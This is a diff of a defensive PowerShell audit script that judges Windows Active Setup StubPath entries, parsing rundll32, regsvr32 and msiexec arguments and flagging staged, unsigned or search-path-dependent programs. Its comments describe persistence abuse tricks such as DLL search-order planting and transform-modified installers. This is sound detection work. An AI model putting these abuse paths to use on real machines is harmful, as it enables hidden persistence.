+# RegisterOCX, Control_RunDLL <cpl> ...) run it.
 function Get-DllSpec {
     param([string]$Spec)
     $s = ([string]$Spec).Trim(' ', "`t")
     $out = @{ Ok = $false; Dll = ''; Export = ''; Tail = '' }
-    $m = [regex]::Match($s, '^"([^"]+)"[ \t]*,[ \t]*([^ \t,]+)[ \t]*(.*)$')
-    if (-not $m.Success) { $m = [regex]::Match($s, '^([^ \t,"]+),[ \t]*([^ \t,]+)[ \t]*(.*)$') }
+    $m = [regex]::Match($s, '^"([^"]+)"[ \t]*,[ \t]*([^ \t,]+)[ \t]*(.*)\z')
+    if (-not $m.Success) { $m = [regex]::Match($s, '^([^ \t,"]+),[ \t]*([^ \t,]+)[ \t]*(.*)\z') }
     if (-not $m.Success) { return $out }
-    if ($m.Groups[2].Value -notmatch $script:RxExport) { return $out }
+    if ($m.Groups[2].Value -cnotmatch $script:RxExport) { return $out }
     $out.Ok = $true
     $out.Dll = $m.Groups[1].Value.Trim(' ', "`t")
     $out.Export = $m.Groups[2].Value
@@ -869,24 +1341,23 @@ function Get-DllSpec {
 
 # PURE. Can every argument of a known setup program be accounted for?
 # Returns @{ Ok; Why (the text that could not be); Files = @( @{ Text; Dll;
-# Sys } ) still to be verified; ByCode (msiexec named a product code); Known
-# (the line is one Windows, Edge or Chrome keeps -- still subject to the
-# files verifying, and to a Sys file being in System32 or SysWOW64) }.
+# Must } ) still to be verified; ByCode (msiexec named a product code); Log
+# (a log file msiexec is told to write: a destination, not something it
+# runs); Known (the line is one Windows, Edge or Chrome keeps -- still
+# subject to the files verifying) }.
 function Get-StockArgAccount {
     param([string]$Kind, [string]$Rest, [string]$Leaf = '')
-    $out = @{ Ok = $true; Why = ''; Files = @(); ByCode = $false; Known = $false }
+    $out = @{ Ok = $true; Why = ''; Files = @(); ByCode = $false; Log = ''; Known = $false }
     $files = New-Object System.Collections.Generic.List[object]
     $t = Get-ArgTokens $Rest
     if (-not $t.Ok) { $out.Ok = $false; $out.Why = [string]$t.Why; return $out }
     $tokens = @($t.Tokens)
     if ($Kind -eq 'stock-inert') {
-        $known = @($script:KnownArgs[$Leaf.ToLowerInvariant()])
+        $bad = Get-UnaccountedArg $Rest
+        if ($bad.Length -gt 0) { $out.Ok = $false; $out.Why = $bad; return $out }
+        $known = @(Get-KnownArgs $Leaf)
         $all = ($tokens.Count -gt 0)
-        foreach ($k in $tokens) {
-            $x = [string]$k.Text
-            if ($k.Quoted -or ($x -notmatch $script:RxSwitch -and $x -notmatch $script:RxWord)) { $out.Ok = $false; $out.Why = $x; return $out }
-            if ($known -notcontains $x) { $all = $false }
-        }
+        foreach ($k in $tokens) { if (-not (Test-InList (Get-AsciiFold ([string]$k.Text)) $known)) { $all = $false } }
         $out.Known = $all
         return $out
     }
@@ -895,42 +1366,60 @@ function Get-StockArgAccount {
         # object that class id names.
         $spec = ([string]$Rest).Trim(' ', "`t")
         $d = Get-DllSpec $spec
-        if (-not $d.Ok) { $out.Ok = $false; $out.Why = $(if ($spec) { $spec } else { 'no DLL' }); return $out }
-        $key = (Get-WinLeaf (([string]$d.Dll) -replace '/', '\')) + ',' + $d.Export
-        if ($d.Tail) { $key = $key + ' ' + ((([string]$d.Tail) -split '[ \t]+') -join ' ') }
-        $out.Known = ($script:KnownDllCalls -contains $key)
+        if (-not $d.Ok) { $out.Ok = $false; $out.Why = $(if ($spec.Length -gt 0) { $spec } else { 'no DLL' }); return $out }
+        $dllLeaf = Get-AsciiFold (Get-WinLeaf (([string]$d.Dll).Replace('/', '\')))
+        if (-not $dllLeaf.Contains('.')) { $dllLeaf = $dllLeaf + '.dll' }
+        $key = $dllLeaf + '|' + [string]$d.Export + '|' + ((@(([string]$d.Tail) -csplit '[ \t]+') | Where-Object { $_.Length -gt 0 }) -join ' ')
+        $out.Known = (Test-InList $key $script:KnownDllCalls)
         # Text after an entry point is handed to it. Only a known line may
         # carry any.
-        if ($d.Tail -and -not $out.Known) { $out.Ok = $false; $out.Why = [string]$d.Tail; return $out }
-        $files.Add(@{ Text = [string]$d.Dll; Dll = $true; Sys = [bool]$out.Known; Must = [bool]$d.Tail })
+        if (([string]$d.Tail).Length -gt 0 -and -not $out.Known) { $out.Ok = $false; $out.Why = [string]$d.Tail; return $out }
+        $files.Add(@{ Text = [string]$d.Dll; Dll = $true; Must = (([string]$d.Tail).Length -gt 0) })
         $out.Files = @($files.ToArray())
         return $out
     }
     if ($Kind -eq 'stock-regsvr') {
         $sw = New-Object System.Collections.Generic.List[string]
+        $valued = ''
         foreach ($k in $tokens) {
             $x = [string]$k.Text
-            if (-not $k.Quoted -and $x -match $script:RxSwitch) { $sw.Add($x); continue }
-            if ($x -match '^[-/]') { $out.Ok = $false; $out.Why = $x; return $out }
-            $files.Add(@{ Text = $x; Dll = $true; Sys = $false; Must = $false })
+            if (-not $k.Quoted -and $x -cmatch $script:RxPlainSwitch) { $sw.Add((Get-AsciiFold $x)); continue }
+            # /i:<text> is handed to the DLL's own install routine.
+            if (-not $k.Quoted -and $x -cmatch $script:RxSwitch) { $sw.Add((Get-AsciiFold $x)); if ($valued.Length -eq 0) { $valued = $x }; continue }
+            if ($x -cmatch '^[-/]') { $out.Ok = $false; $out.Why = $x; return $out }
+            $files.Add(@{ Text = $x; Dll = $true; Must = $false })
         }
         if ($files.Count -eq 0) { $out.Ok = $false; $out.Why = 'no DLL'; return $out }
         if ($files.Count -eq 1) {
+            $dllLeaf = Get-AsciiFold (Get-WinLeaf (([string]$files[0].Text).Replace('/', '\')))
+            if (-not $dllLeaf.Contains('.')) { $dllLeaf = $dllLeaf + '.dll' }
             # Sorted by character code, not by the machine's language rules.
-            $swl = [string[]]@($sw.ToArray() | ForEach-Object { $_.ToLowerInvariant() })
+            $swl = [string[]]@($sw.ToArray())
             [Array]::Sort($swl, [StringComparer]::Ordinal)
-            $key = (Get-WinLeaf (([string]$files[0].Text) -replace '/', '\')).ToLowerInvariant() + ' ' + ($swl -join ' ')
-            if ($script:KnownRegsvr -contains $key) { $out.Known = $true; $files[0].Sys = $true }
+            $out.Known = (Test-InList ($dllLeaf + '|' + ($swl -join ' ')) $script:KnownRegsvr)
         }
+        if ($valued.Length -gt 0 -and -not $out.Known) { $out.Ok = $false; $out.Why = $valued; return $out }
+        if ($out.Known) { $files[0].Must = $true }
         $out.Files = @($files.ToArray())
         return $out
     }
     if ($Kind -eq 'stock-msi') {
-        foreach ($k in $tokens) {
+        for ($i = 0; $i -lt $tokens.Count; $i++) {
+            $k = $tokens[$i]
             $x = [string]$k.Text
-            if ($x -match $script:RxGuid -or $x -match $script:RxSwitchGuid) { $out.ByCode = $true; continue }
-            if (-not $k.Quoted -and ($x -match $script:RxSwitch -or $x -match $script:RxMsiProp)) { continue }
-            if ($x -notmatch '^[-/]' -and $x -match '(?i)\.(msi|msp|mst)$') { $files.Add(@{ Text = $x; Dll = $false; Sys = $false; Must = $false }); continue }
+            if (-not $k.Quoted -and (Get-AsciiFold $x) -cmatch $script:RxMsiLog) {
+                # The next argument is where the log goes.
+                if ($i + 1 -ge $tokens.Count -or $out.Log.Length -gt 0) { $out.Ok = $false; $out.Why = $x; return $out }
+                $i++
+                $out.Log = [string]$tokens[$i].Text
+                continue
+            }
+            if ($x -cmatch $script:RxGuid -or $x -cmatch $script:RxSwitchGuid) { $out.ByCode = $true; continue }
+            if (-not $k.Quoted -and $x -cmatch $script:RxMsiSwitch) { continue }
+            # A package or a patch. A transform (.mst) can rewrite a signed
+            # package, and a PROPERTY=value is handed to the package's own
+            # actions: neither is accounted for.
+            if ($x -cnotmatch '^[-/]' -and (Get-AsciiFold $x) -cmatch '\.(msi|msp)\z') { $files.Add(@{ Text = $x; Dll = $false; Must = $false }); continue }
             $out.Ok = $false; $out.Why = $x; return $out
         }
         if ($files.Count -eq 0 -and -not $out.ByCode) { $out.Ok = $false; $out.Why = $(if ($tokens.Count) { 'no package' } else { 'no arguments' }); return $out }
@@ -945,129 +1434,48 @@ function Get-StockArgAccount {
 # known setup program is handed: Get-FileFacts' answer for the file Windows
 # would load, or a State of 'relative' (a path this check cannot place),
 # 'unplaced' (a name without a folder that is nowhere on the search path) or
-# 'notlocal'. A name with no folder is looked for beside the program, in
-# System32, then on the search path; a DLL named without an extension gets
-# .dll, as LoadLibrary gives it.
+# 'notlocal'. A DLL named without an extension is loaded as <name>.dll (the
+# loader adds it; Microsoft documents the same default for rundll32), so that
+# file is the one judged -- never a file by the bare name beside it. A name
+# with no folder is looked for beside the program, in System32, then on the
+# search path.
 function Get-HandedFacts {
     param([string]$Text, [bool]$Dll, [string]$HostDir, [scriptblock]$Probe, [scriptblock]$DriveKind, [scriptblock]$Which, [string]$SystemRoot)
-    $t = (([string]$Text).Trim(' ', "`t")) -replace '/', '\'
-    if (-not $t) { return @{ State = 'relative'; RealPath = '' } }
-    if ($t -match '^\\') { return @{ State = 'notlocal'; RealPath = $t } }
-    $names = New-Object System.Collections.Generic.List[string]
-    $names.Add($t)
-    if ($Dll -and (Get-WinLeaf $t) -notmatch '\.') { $names.Add($t + '.dll') }
+    $t = ([string]$Text).Trim(' ', "`t").Replace('/', '\')
+    if ($t.Length -eq 0) { return @{ State = 'relative'; RealPath = '' } }
+    if ($t -cmatch '^\\') { return @{ State = 'notlocal'; RealPath = $t } }
+    $name = $t
+    if ($Dll -and -not (Get-WinLeaf $t).Contains('.')) { $name = $t + '.dll' }
     $cands = New-Object System.Collections.Generic.List[string]
     $bare = $false
-    if ($t -match '^[A-Za-z]:\\') { foreach ($n in $names) { $cands.Add($n) } }
-    elseif ($t -match '\\') { return @{ State = 'relative'; RealPath = $t } }
+    if ($t -cmatch '^[A-Za-z]:\\') { $cands.Add($name) }
+    elseif ($t.Contains('\')) { return @{ State = 'relative'; RealPath = $t } }
     else {
         $bare = $true
-        foreach ($n in $names) {
-            if (-not (Test-PlainName $n)) { return @{ State = 'notlocal'; RealPath = $t } }
-            if ($HostDir) { $cands.Add((Join-WinPath $HostDir $n)) }
-            $cands.Add((Join-WinPath (Join-WinPath $SystemRoot 'System32') $n))
-            $w = Find-OnSearchPath $n $Which
-            if ($w) { $cands.Add($w) }
-        }
+        if (-not (Test-PlainName $name)) { return @{ State = 'notlocal'; RealPath = $t } }
+        if ($HostDir.Length -gt 0) { $cands.Add((Join-WinPath $HostDir $name)) }
+        $cands.Add((Join-WinPath (Join-WinPath $SystemRoot 'System32') $name))
     }
     $first = $null
     foreach ($c in $cands) {
         $f = Get-FileFacts $c $Probe $DriveKind
         if ($null -eq $first) { $first = $f }
-        if ($f.State -ne 'absent' -and $f.State -ne 'dir') { return $f }
+        if (-not ($f.State -eq 'absent' -or $f.State -eq 'dir')) { return $f }
+    }
+    if ($bare) {
+        # The search path is asked only when the name is in neither place:
+        # a lookup that was not needed must not report folders it skipped.
+        $w = Find-OnSearchPath $name $Which
+        if ($w.Length -gt 0) {
+            $f = Get-FileFacts $w $Probe $DriveKind
+            if (-not ($f.State -eq 'absent' -or $f.State -eq 'dir')) { return $f }
+        }
     }
     # A name without a folder that is nowhere: wherever on the search path a
     # file by that name is put later, it would be loaded.
-    if ($bare) { return @{ State = 'unplaced'; RealPath = $t } }
+    if ($bare) { return @{ State = 'unplaced'; RealPath = $name } }
     if ($null -eq $first) { return @{ State = 'relative'; RealPath = $t } }
     return $first
-}
-
-# PURE. A path as an argument carries it: "<dll>,<entry>" ends at the comma,
-# and a closing brace or bracket is not part of the name.
-function Get-CutPath {
-    param([string]$P)
-    $q = ([string]$P).Trim(' ', "`t").TrimEnd('}', ')', ';', "'")
-    $m = [regex]::Match($q, '^(.*?\.[A-Za-z0-9]{1,5})[,#]')
-    if ($m.Success) { return $m.Groups[1].Value }
-    return $q.TrimEnd(',')
-}
-
-# PURE (the disk only through Get-FileFacts). One drive path found in another
-# vendor's arguments. It may hold spaces, so every reading of it is tried, as
-# CreateProcess would. Returns @{ Kind; Text } or $null.
-function Get-VendorPathConcern {
-    param([string]$Text, [scriptblock]$Probe, [scriptblock]$DriveKind, [string]$SystemRoot)
-    $full = Get-CutPath $Text
-    $reads = New-Object System.Collections.Generic.List[string]
-    $n = 0
-    foreach ($m in [regex]::Matches($full, '[ \t]+')) {
-        $n++
-        if ($n -gt 8) { break }
-        $reads.Add((Get-CutPath $full.Substring(0, $m.Index)))
-    }
-    $reads.Add($full)
-    for ($i = 0; $i -lt $reads.Count; $i++) {
-        $g = Get-FileFacts $reads[$i] $Probe $DriveKind
-        $real = [string]$g.RealPath
-        if ($g.State -eq 'reparse') { return @{ Kind = 'notlocal'; Text = $real } }
-        if ($g.State -eq 'notlocal') {
-            if ($i -eq 0) { return @{ Kind = 'notlocal'; Text = $real } }
-            continue
-        }
-        if (Test-StagingText $real) { return @{ Kind = 'staged'; Text = $real } }
-        if ($script:HostLeaves -contains (Get-WinLeaf $real).ToLowerInvariant()) { return @{ Kind = 'host'; Text = $real } }
-        $code = ($real -match $script:CodeExtRx)
-        if ($g.State -eq 'absent') {
-            if ($code -and -not (Test-AdminOnlyPath $real $SystemRoot)) { return @{ Kind = 'prestaged'; Text = $real } }
-            continue
-        }
-        if ($g.State -eq 'dir') { continue }
-        # A file that exists: code by its name, or a program file whatever
-        # its name (the probe read its first two bytes), must be signed.
-        if (($code -or $g.Pe) -and $g.State -ne 'signed') { return @{ Kind = 'unsigned'; Text = $real } }
-    }
-    return $null
-}
-
-# PURE (the disk only through Get-FileFacts). What another vendor's signed
-# program is handed that this check can recognise as trouble: the first of
-# @{ Kind = unreadable|url|unc|notlocal|staged|host|unsigned|prestaged|
-# endpoint|relative; Text }, or $null. A data file (a .xml, a .dat that is
-# not a program file) is not judged: that vendor's program reads its own
-# files.
-function Get-VendorArgConcern {
-    param([string]$Rest, [scriptblock]$Probe, [scriptblock]$DriveKind, [string]$SystemRoot)
-    $t = Get-ArgTokens $Rest
-    if (-not $t.Ok) { return @{ Kind = 'unreadable'; Text = [string]$t.Why } }
-    foreach ($k in @($t.Tokens)) {
-        $x = [string]$k.Text
-        $u = [regex]::Match($x, $script:UrlRx)
-        if ($u.Success) { return @{ Kind = 'url'; Text = $u.Value } }
-        # (C:\\dir is a drive path written with doubled backslashes, not a
-        # network path.)
-        $xu = ($x -replace '/', '\') -replace '(?<![A-Za-z0-9])([A-Za-z]:)\\+', '$1\'
-        $n = [regex]::Match($xu, '(?:^|[ \t:=,;({])(\\\\[^\\ \t][^ \t]*)')
-        if ($n.Success) { return @{ Kind = 'unc'; Text = (Get-CutPath $n.Groups[1].Value) } }
-        $outside = $x
-        $d = [regex]::Match($x, '(?:^|[ \t:=,;({])([A-Za-z]:[\\/].*)$')
-        if ($d.Success) {
-            $outside = $x.Substring(0, $d.Groups[1].Index)
-            $c = Get-VendorPathConcern -Text $d.Groups[1].Value -Probe $Probe -DriveKind $DriveKind -SystemRoot $SystemRoot
-            if ($null -ne $c) { return $c }
-        }
-        # A plain switch is not a host: /cmd is a switch some programs have.
-        if (-not $k.Quoted -and $x -match $script:RxPlainSwitch) { continue }
-        $h = [regex]::Match($outside, $script:HostNameRx)
-        if ($h.Success) { return @{ Kind = 'host'; Text = $h.Value } }
-        $ep = [regex]::Match($outside, $script:EndpointRx)
-        if ($ep.Success) { return @{ Kind = 'endpoint'; Text = $ep.Value } }
-        if (-not $d.Success) {
-            $r = [regex]::Match($x, '(?:^|[=:])([^=:"]*\.[A-Za-z0-9]{1,11})$')
-            if ($r.Success -and $r.Groups[1].Value -match $script:CodeExtRx) { return @{ Kind = 'relative'; Text = $r.Groups[1].Value } }
-        }
-    }
-    return $null
 }
 
 # PURE. The folders the per-user variables in a StubPath stand for, on this
@@ -1075,147 +1483,196 @@ function Get-VendorArgConcern {
 function Get-PerUserRoots {
     param([string]$Raw)
     $roots = New-Object System.Collections.Generic.List[string]
-    foreach ($m in [regex]::Matches([string]$Raw, '%([A-Za-z_][A-Za-z0-9_]*)%')) {
-        $src = $script:PerUserVars[$m.Groups[1].Value.ToUpperInvariant()]
-        if (-not $src) { continue }
-        $v = [string][Environment]::GetEnvironmentVariable($src)
-        if ($v.Length -ge 6 -and $roots -notcontains $v) { $roots.Add($v) }
+    foreach ($m in [regex]::Matches((Get-AsciiFold ([string]$Raw)), '%([a-z_][a-z0-9_]*)%')) {
+        $name = $m.Groups[1].Value
+        $src = ''
+        if ((Test-Same $name 'userprofile') -or (Test-Same $name 'username')) { $src = 'USERPROFILE' }
+        elseif (Test-Same $name 'appdata') { $src = 'APPDATA' }
+        elseif (Test-Same $name 'localappdata') { $src = 'LOCALAPPDATA' }
+        elseif (Test-Same $name 'homepath') { $src = 'HOMEPATH' }
+        if ($src.Length -eq 0) { continue }
+        $v = Get-AsciiFold ([string][Environment]::GetEnvironmentVariable($src))
+        if ($v.Length -ge 6 -and -not (Test-InList $v @($roots.ToArray()))) { $roots.Add($v) }
     }
     return @($roots.ToArray())
 }
 function Test-PerUserText {
     param([string]$Text, [string[]]$Roots)
-    foreach ($r in @($Roots)) { if ($r -and ([string]$Text).IndexOf($r, [StringComparison]::OrdinalIgnoreCase) -ge 0) { return $true } }
+    $t = Get-AsciiFold ([string]$Text)
+    foreach ($r in @($Roots)) { if ($r -and $t.Contains([string]$r)) { return $true } }
     return $false
 }
 
-# PURE. One Active Setup entry. Returns @{ Sev; Line; File } -- File is the
+# PURE. One Active Setup command, graded as if it were switched on. Returns
+# @{ Sev; Tier; Line; File } -- Tier is known | listed | raised; File is the
 # program when it is a local file that exists (for the "when:" line). Every
 # WARNING and CRITICAL line begins "Active Setup '<component>' StubPath",
 # "... runs" or "... names": tests\assert_printed_findings_raised.ps1 and
 # tools\top_findings.ps1 match on that.
-function Get-StubVerdict {
-    param([string]$Component, [string]$Stub, [string]$IsInstalled, [string]$Kind = 'String',
-          [scriptblock]$Probe, [scriptblock]$DriveKind, [scriptblock]$Which,
+function Get-StubGrade {
+    param([string]$Component, [string]$Stub, [scriptblock]$Probe, [scriptblock]$DriveKind, [scriptblock]$Which,
           [string]$SystemRoot = $env:SystemRoot, [string]$SystemDrive = '', [string]$Shown = '', [int]$Depth = 0)
-    if (-not $SystemDrive) { $SystemDrive = $SystemRoot.Substring(0, 2) }
+    if ($SystemDrive.Length -eq 0) { $SystemDrive = $SystemRoot.Substring(0, 2) }
     $label = "Active Setup '$Component'"
     $tail = "at every user's next sign-in"
-    if ($Kind -and @('String', 'ExpandString') -notcontains $Kind) {
-        return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label StubPath is not text: the value is stored as $Kind, which no setup program writes there -- read it by hand (T1547.014)." }
-    }
+    $tech = '(T1547.014)'
     # The raw text decides what runs (a doubled space in a folder name is
     # part of the name); the cleaned form is only for display.
     $raw = ([string]$Stub).Trim(' ', "`t", "`r", "`n")
     $s = $Shown
-    if (-not $s) { $s = Get-CleanText $raw }
+    if ($s.Length -eq 0) { $s = Get-CleanText $raw }
     if ($raw.Length -gt $script:MaxStubLength) {
-        return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label StubPath is $($raw.Length) characters long -- not parsed; no setup command needs that. It begins: $($s.Substring(0, [Math]::Min(120, $s.Length))) (T1547.014)." }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath is $($raw.Length) characters long -- not parsed; no setup command needs that. It begins: $($s.Substring(0, [Math]::Min(120, $s.Length))) $tech." }
     }
-    if ($Depth -eq 0 -and [string]$IsInstalled -eq '0') { return @{ Sev = 'OK'; File = ''; Line = "[INFO] $label is switched off (IsInstalled=0), so Windows does not run it: $s" } }
-    $x = $raw
-    try { $x = [Environment]::ExpandEnvironmentVariables($raw) } catch {}
+    $x = Expand-StubText $raw
+    if ($x.Length -gt $script:MaxStubLength) {
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath grows to $($x.Length) characters once its %variables% are filled in -- not parsed; no setup command needs that. It begins: $($s.Substring(0, [Math]::Min(120, $s.Length))) $tech." }
+    }
+    if ($x -cmatch '[\x00-\x08\x0A-\x1F\x7F]') {
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath holds a line break or another control character, which no setup command does -- not parsed: $s $tech." }
+    }
+    $xf = Get-AsciiFold $x
     $pu = @(Get-PerUserRoots $raw)
     # Windows' own two argument-only entries, by exact text: nothing runs
     # unless a file by that name is where Windows would look.
-    if ($Depth -eq 0 -and $script:StockArgOnly -ccontains $raw) {
+    if ($Depth -eq 0 -and (Test-InList $raw $script:StockArgOnly)) {
         $where = ''; $g = $null
-        if ($raw.StartsWith('/')) {
+        if (Test-Starts $raw '/') {
             $where = $SystemDrive.TrimEnd('\') + '\' + $raw.TrimStart('/') + '.exe'
             $g = Get-FileFacts $where $Probe $DriveKind
         } else {
             $where = $raw + '.exe'
             $w = Find-OnSearchPath $where $Which
-            if ($w) { $g = Get-FileFacts $w $Probe $DriveKind }
+            if ($w.Length -gt 0) { $g = Get-FileFacts $w $Probe $DriveKind }
         }
-        if ($null -ne $g -and $g.State -ne 'absent' -and $g.State -ne 'dir') {
-            return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label StubPath names no program, only arguments ($s), and Windows would find $(Get-CleanText ([string]$g.RealPath)) for it: that file runs $tail -- read what it is (T1547.014)." }
+        if ($null -ne $g -and (Test-Present $g)) {
+            return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath names no program, only arguments ($s), and Windows would find $(Get-CleanText ([string]$g.RealPath)) for it: that file runs $tail -- read what it is $tech." }
         }
-        return @{ Sev = 'OK'; File = ''; Line = "[INFO] $label StubPath names no program, only arguments ($s) -- nothing by that name is where Windows would look from this account (no $where). This exact text is Windows' own entry; another account's own PATH folders are not visible from here." }
+        return @{ Sev = 'OK'; Tier = 'listed'; File = ''; Line = "[INFO] $label StubPath names no program, only arguments ($s) -- nothing by that name was found where this audit could look from this account (no $where). This exact text is Windows' own entry; another account's own PATH folders are not visible from here." }
     }
-    foreach ($rx in @($script:StrongContent + $script:LauncherContent)) {
-        if ($x -match $rx) { return @{ Sev = 'CRITICAL'; File = ''; Line = "[CRITICAL] $label StubPath carries attack-shaped command content ($rx) and runs ${tail}: $s (T1547.014)" } }
+    foreach ($rx in $script:ToolContent) {
+        if ($xf -cmatch $rx) { return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = ''; Line = "[CRITICAL] $label StubPath carries attack-shaped command content ($rx) and runs ${tail}: $s $tech" } }
+    }
+    if ($xf -cmatch '(?<![a-z0-9_])(powershell|pwsh)(?![a-z0-9_])') {
+        foreach ($rx in $script:PowerShellContent) {
+            if ($xf -cmatch $rx) { return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = ''; Line = "[CRITICAL] $label StubPath carries attack-shaped command content ($rx) and runs ${tail}: $s $tech" } }
+        }
+    }
+    # An address where a program belongs: CreateProcess cannot run it, but a
+    # shell would open it.
+    if ((Get-AsciiFold (Get-FirstToken $x)) -cmatch '^[a-z][a-z0-9+-]{1,15}:(?://|[^\\/])') {
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath names an address, not a program: $s -- if Windows hands it to the shell it is opened $tail $tech." }
     }
     $r = Resolve-StubProgram -Line $x -Probe $Probe -DriveKind $DriveKind -Which $Which -SystemRoot $SystemRoot -SystemDrive $SystemDrive
-    if (Test-StagingText $x) {
+    $p = [string]$r.Program
+    $pv = Get-CleanText $p
+    $f = $r.Facts
+    $cls = $null
+    if ($r.Shape -eq 'found' -and $f.State -eq 'signed') { $cls = Get-ProgramClass -Path $p -Facts $f -SystemRoot $SystemRoot }
+    # msiexec is told where to write its log: a destination, not something it
+    # runs, so a log under %TEMP% is not "a file in a staging path".
+    $acct = $null; $skip = ''
+    if ($null -ne $cls -and (Test-InList ([string]$cls.Kind) @('stock-inert', 'stock-rundll', 'stock-regsvr', 'stock-msi'))) {
+        $acct = Get-StockArgAccount -Kind ([string]$cls.Kind) -Rest ([string]$r.Rest) -Leaf ([string]$cls.Leaf)
+        if ($acct.Ok) { $skip = [string]$acct.Log }
+    }
+    if (Test-StagingText $x $skip) {
         # CRITICAL whatever the program is; the resolved program only decides
         # whether the line says "runs" or "hands".
         $ft = Get-FirstToken $x
         $stg = @(@($r.Tried) | Where-Object { Test-StagingText $_ })
-        if ($r.Shape -eq 'found' -and (Test-StagingText ([string]$r.Program))) { return @{ Sev = 'CRITICAL'; File = ''; Line = "[CRITICAL] $label StubPath runs $(Get-CleanText ([string]$r.Program)) from a staging path ${tail}: $s (T1547.014)" } }
-        if ($r.Shape -eq 'notfound' -and $stg.Count) { return @{ Sev = 'CRITICAL'; File = ''; Line = "[CRITICAL] $label StubPath runs $(Get-CleanText ([string]$stg[0])) from a staging path $tail -- the file is not there yet: $s (T1547.014)" } }
-        if (Test-StagingText $ft) { return @{ Sev = 'CRITICAL'; File = ''; Line = "[CRITICAL] $label StubPath runs $(Get-CleanText $ft) from a staging path ${tail}: $s (T1547.014)" } }
-        $to = Get-WinLeaf ($ft -replace '/', '\')
-        if ($r.Shape -eq 'found') { $to = (Get-WinLeaf ([string]$r.Program)).ToLowerInvariant() }
-        return @{ Sev = 'CRITICAL'; File = ''; Line = "[CRITICAL] $label StubPath hands a file in a staging path to $(Get-CleanText $to) ${tail}: $s (T1547.014)" }
+        if ($r.Shape -eq 'found' -and (Test-StagingText $p)) { return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = ''; Line = "[CRITICAL] $label StubPath runs $pv from a staging path ${tail}: $s $tech" } }
+        if ($r.Shape -eq 'notfound' -and $stg.Count) { return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = ''; Line = "[CRITICAL] $label StubPath runs $(Get-CleanText ([string]$stg[0])) from a staging path $tail -- the file is not there yet: $s $tech" } }
+        if (Test-StagingText $ft) { return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = ''; Line = "[CRITICAL] $label StubPath runs $(Get-CleanText $ft) from a staging path ${tail}: $s $tech" } }
+        $to = Get-WinLeaf ($ft.Replace('/', '\'))
+        if ($r.Shape -eq 'found') { $to = Get-AsciiFold (Get-WinLeaf $p) }
+        return @{ Sev = 'CRITICAL'; Tier = 'raised'; File = ''; Line = "[CRITICAL] $label StubPath hands a file in a staging path to $(Get-CleanText $to) ${tail}: $s $tech" }
     }
-    if ($r.Shape -eq 'none') { return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label StubPath names no file this check could resolve: $s -- read it by hand (T1547.014)." } }
+    if ($r.Shape -eq 'none') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath names no file this check could resolve: $s -- read it by hand $tech." } }
     if ($r.Shape -eq 'notlocal') {
-        if ($null -ne $r.Facts -and $r.Facts.State -eq 'reparse') { return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label StubPath names a program whose path runs through a link or a placeholder ($(Get-CleanText ([string]$r.Facts.Link))) -- not followed and not opened by this audit; what is behind it runs ${tail}: $s (T1547.014)." } }
-        return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label StubPath names a program that is not a plain file on a local fixed drive ($(Get-CleanText ([string]$r.Program))) -- not opened by this audit; it would run from there ${tail}: $s (T1547.014)." }
+        if ($null -ne $f -and $f.State -eq 'reparse') { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath names a program whose path runs through a link or a placeholder ($(Get-CleanText ([string]$f.Link))) -- not followed and not opened by this audit; what is behind it runs ${tail}: $s $tech." } }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath names a program that is not a plain file on a local fixed drive ($pv) -- not opened by this audit; it would run from there ${tail}: $s $tech." }
     }
     if ($r.Shape -eq 'relative') {
-        return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label StubPath names a program by a relative path ($(Get-CleanText ([string]$r.Program))): where that lands depends on the folder Windows starts the command in, which this check cannot know: $s -- read it by hand (T1547.014)." }
+        return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath names a program by a relative path ($pv): where that lands depends on the folder Windows starts the command in, which this check cannot know: $s -- read it by hand $tech." }
     }
     if ($r.Shape -eq 'notfound') {
         $tried = @($r.Tried)
-        if ($r.Bare) { return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label StubPath names a program without its folder ($(Get-CleanText (Get-FirstToken $x))), and this account's search path does not hold it: a file by that name on a user's search path would run ${tail}: $s (T1547.014)." } }
+        if ($r.Bare) { return @{ Sev = 'WARNING'; Tier = 'raised'; File = ''; Line = "[WARNING] $label StubPath names a program without its folder ($(Get-CleanText (Get-FirstToken $x))), and this account's search path does not hold it: a file by that name on a user's search path would run ${tail}: $s $tech." } }
         $named = Get-CleanText ([string]$r.Named)
         $stg = @($tried | Where-Object { Test-StagingText $_ })
-        if ($stg.Count) { return @{ Sev = 'CRITICAL'; File = ''; Line = "[CRITICAL] $label StubPath runs $(Get-CleanText ([string]$stg[0])) from a staging path $tail -- the file is not there yet: $s (T1547.014)" } }
-        if ($r.Unsure) { return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label names $named, which is not on disk, and the line can also be read as $(Get-CleanText ([string]$r.Unsure)), which is not a plain file on a local fixed drive -- not opened by this audit, so it cannot say that nothing runs: $s (T1547.014)." } }
-        if ($r.Truncated) { return @{ Sev = 'WARNING'; File = ''; Line = "[WARNING] $label names $named, which is not on disk, and the line has more words than this check reads as a path ($($script:MaxTries)), so it cannot say that nothing runs: $s (T1547.014)." } }
